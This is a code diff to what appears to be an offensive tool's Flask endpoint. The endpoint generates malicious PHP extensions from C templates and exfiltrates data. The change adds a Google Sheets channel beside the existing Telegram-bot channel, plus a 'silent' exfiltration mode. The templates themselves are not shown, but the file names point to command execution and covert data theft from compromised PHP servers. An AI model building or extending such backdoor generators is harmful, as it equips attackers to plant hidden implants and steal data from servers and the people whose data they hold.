@@ -126,15 +126,26 @@ def generate_extension():
         extra_functionality = ''
         extra_includes = ''
         
-        if exfil == "telegram_debug" or exfil == "telegram":
-            telegram_chat_id = request.args.get("telegram_chat_id")
-            telegram_bot_token = request.args.get("telegram_bot_token")
+        match exfil:
+            case 'telegram_debug' | 'telegram':
+                telegram_chat_id = request.args.get("telegram_chat_id")
+                telegram_bot_token = request.args.get("telegram_bot_token")
 
-        if request.args.get("silent", "false").lower() == "false": 
-            extra_functionality_template = 'php_extensions/https/https_exec_call_telegram.c'
-        else:
-            # if we want silent mode
-            extra_functionality_template = 'php_extensions/https/https_silentexfil_call_telegram.c'
+                if request.args.get("silent", "false").lower() == "false": 
+                    extra_functionality_template = 'php_extensions/https/https_exec_call_telegram.c'
+                else:
+                    # if we want silent mode
+                    extra_functionality_template = 'php_extensions/https/https_silentexfil_call_telegram.c'
+            case 'gsheet':
+                gsheet_script_token = request.args.get("script_token")
+
+                if request.args.get("silent", "false").lower() == "false":
+                    extra_functionality_template = 'php_extensions/https/https_exec_call_gsheet.c'
+                else:
+                    # TODO: Silent mode
+                    pass
+            case _:
+                pass
 
         # if we want to use exfiltration functionality,
         match exfil:
@@ -152,6 +163,13 @@ def generate_extension():
                     extra_functionality_template,
                     telegram_chat_id=telegram_chat_id, 
                     telegram_bot_token=telegram_bot_token
+                )
+                extra_includes = render_template('php_extensions/https/https_base.c', exfil_method = function_required)
+            case 'gsheet':
+                function_required = render_template('php_extensions/https/https_function_gsheet.c')
+                extra_functionality = render_template(
+                    extra_functionality_template,
+                    gsheet_script_token=gsheet_script_token
                 )
                 extra_includes = render_template('php_extensions/https/https_base.c', exfil_method = function_required)
             case _:
